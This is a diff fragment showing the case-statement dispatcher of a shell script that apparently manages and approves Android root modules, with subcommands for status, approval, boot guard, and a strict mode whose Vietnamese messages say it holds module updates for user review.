+  status) cmd_status;;
+  approve) shift; if [ "$1" = all ]; then for p in $(ls "$RG_DATA/pending" | grep -v '\.'); do approve_mod "$p"; done; else approve_mod "$1"; fi;;
+  baseline) cmd_baseline;;
+  boot-guard) shift; cmd_boot_guard "$1";;
+  boot-ok) boot_ok;;
+  kpm) shift; cmd_kpm "$1";;
+  splash) shift; cmd_splash "$1";;
+  sugate) shift; cmd_sugate "$@";;
+  bl) shift; cmd_bl "$1";;
+  strict) shift; case "$1" in on) touch "$RG_DATA/strict"; say "Đã BẬT chế độ nghiêm ngặt: mọi bản cập nhật module sẽ bị giữ lại (tắt) chờ bạn duyệt.";; off) rm -f "$RG_DATA/strict"; say "Đã tắt chế độ nghiêm ngặt.";; *) [ -f "$RG_DATA/strict" ] && say "Nghiêm ngặt: BẬT" || say "Nghiêm ngặt: TẮT";; esac;;
+  test) shift; cmd_test "$1";;
+  help) shift; usage "$1";;
+  *) usage;;
+esac
